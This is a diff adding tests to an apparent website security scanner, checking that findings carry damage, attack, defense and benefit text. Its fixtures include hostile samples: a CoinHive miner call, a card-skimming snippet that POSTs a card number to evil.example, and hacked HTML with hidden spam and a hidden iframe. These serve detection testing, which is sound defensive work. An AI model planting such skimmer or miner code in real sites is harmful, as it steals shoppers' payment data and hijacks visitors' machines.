@@ -263,3 +263,60 @@ def test_scan_url_external_fetch_failure_reported():
                       tls_checker=lambda u: {"days_left": 90, "issuer": "x",
                                              "protocol": "TLSv1.3", "expires": "y"})
     assert any("could not be fetched" in f["title"] for f in report["findings"])
+
+
+# --- scan-report rule: damage / attacks / defense / benefit on every finding ---
+def _assert_guidance(findings):
+    assert findings, "expected findings"
+    for f in findings:
+        assert f.impact and len(f.impact) > 40, f.title
+        assert isinstance(f.attacks, list) and len(f.attacks) >= 1, f.title
+        assert f.defense and len(f.defense) > 20, f.title
+        assert f.benefit and len(f.benefit) > 20, f.title
+        d = f.to_dict()
+        assert d["impact"] and d["attacks"] and d["defense"] and d["benefit"]
+
+def test_guidance_on_header_findings():
+    _assert_guidance(analyze_headers({}, "https://example.com"))
+    _assert_guidance(analyze_headers(
+        {"Content-Security-Policy": "script-src 'self' 'unsafe-inline'"},
+        "https://example.com"))
+
+def test_guidance_on_js_findings():
+    _assert_guidance(analyze_js("var m=new CoinHive.Anonymous('k'); m.start();"))
+    _assert_guidance(analyze_js(
+        "document.querySelectorAll('input'); var c=document.getElementById('card_number');"
+        "fetch('https://evil.example/x',{method:'POST',body:c.value});"
+        "document.addEventListener('submit',function(){});",
+        base_url="https://shop.example/checkout"))
+
+def test_guidance_on_tls_cookie_redirect_html():
+    _assert_guidance(analyze_tls({"days_left": -3, "issuer": "X", "protocol": "TLSv1"}, "https://example.com"))
+    _assert_guidance(analyze_tls(None, "https://example.com"))
+    _assert_guidance(analyze_cookies({"Set-Cookie": "sid=abc"}, "https://example.com"))
+    _assert_guidance(analyze_redirects(
+        [{"url": "https://example.com", "status": 302}], "http://evil.top/"))
+    findings, _ = analyze_html(
+        "<html><body>hacked by x<div style='display:none'>viagra casino</div>"
+        "<iframe src='https://evil.example' style='display:none'></iframe>"
+        "<script src='http://cdn.example/a.js'></script></body></html>",
+        "https://example.com")
+    _assert_guidance(findings)
+
+def test_guidance_in_scan_report_and_text():
+    def fake(url):
+        return FetchResult(url=url, final_url=url, status=200, headers={},
+                           body="<html><body>hi</body></html>",
+                           redirect_chain=[{"url": url, "status": 200}])
+    report = scan_url("https://example.com", fetcher=fake,
+                      tls_checker=lambda u: {"days_left": 90, "protocol": "TLSv1.3",
+                                             "issuer": "X", "expires": "soon"},
+                      fetch_external_scripts=False)
+    assert report["findings"]
+    for f in report["findings"]:
+        assert f["impact"] and f["attacks"] and f["defense"] and f["benefit"]
+        assert f["why"] and f["fix"]  # backward compat
+    text = format_frontend_text(report)
+    for label in ("Damage / risk:", "Possible attacks:", "How to defend:",
+                  "Benefit of fixing:"):
+        assert label in text
